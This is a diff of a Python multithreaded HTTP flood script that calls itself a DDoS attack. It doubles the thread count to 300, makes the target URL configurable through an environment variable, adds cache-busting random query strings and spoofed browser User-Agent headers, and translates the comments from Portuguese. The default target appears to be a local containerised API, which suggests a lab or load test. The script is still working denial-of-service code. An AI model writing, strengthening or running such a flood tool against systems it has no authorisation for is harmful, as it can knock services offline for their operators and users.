@@ -3,17 +3,17 @@ import requests
 import time
 import random
 import logging
+import os
 
-# Configurar logging
 logging.basicConfig(level=logging.INFO)
 logger = logging.getLogger(__name__)
 
-TARGET_URL = "http://api:5000/api/v1/data"
-NUM_THREADS = 150  # Aumentado para 150 threads
-DURATION = 120  # 2 minutos
+TARGET_URL = os.getenv('TARGET_URL', 'http://api:5000')
+NUM_THREADS = 300  # Increased thread count
+DURATION = 120
 
 def attack(thread_id):
-    logger.info(f"Thread {thread_id} iniciada")
+    logger.info(f"Thread {thread_id} started")
     session = requests.Session()
     headers = {
         "User-Agent": f"Mozilla/5.0 (X11; Linux x86_64) Thread-{thread_id}",
@@ -26,24 +26,20 @@ def attack(thread_id):
     
     while time.time() < end_time:
         try:
-            # Gera um caminho aleatório para burlar cache
-            path = f"?rand={random.randint(1,100000)}&thread={thread_id}&count={request_count}"
-            session.get(TARGET_URL + path, headers=headers, timeout=1)
+            path = f"/api/v1/data?rand={random.randint(1,100000)}"
+            session.get(f"{TARGET_URL}{path}", headers=headers, timeout=1)
             request_count += 1
-            
-            # Pequeno delay para evitar saturação imediata do socket
-            time.sleep(0.001)
+            time.sleep(0.001)  # Reduced sleep time
             
         except Exception as e:
-            # Ignora erros para manter o ataque
-            pass
+            logger.debug(f"Thread {thread_id} error: {str(e)}")
+            time.sleep(0.1)
     
-    logger.info(f"Thread {thread_id} finalizada - {request_count} requests")
+    logger.info(f"Thread {thread_id} finished - {request_count} requests")
 
 def main():
-    logger.info(f"🔥 Iniciando ataque DDoS com {NUM_THREADS} threads...")
+    logger.info(f"🔥 Starting DDoS attack with {NUM_THREADS} threads to {TARGET_URL}")
     
-    # Criar e iniciar threads
     threads = []
     for i in range(NUM_THREADS):
         thread = threading.Thread(target=attack, args=(i,))
@@ -51,12 +47,10 @@ def main():
         thread.start()
         threads.append(thread)
     
-    # Aguardar término
-    time.sleep(DURATION)
+    for thread in threads:
+        thread.join()
     
-    # Contagem total de requests
-    total_requests = sum(t.request_count for t in threads if hasattr(t, 'request_count'))
-    logger.info(f"✅ Ataque concluído - Total: ~{total_requests} requests")
+    logger.info("✅ Attack completed")
 
 if __name__ == "__main__":
     main()
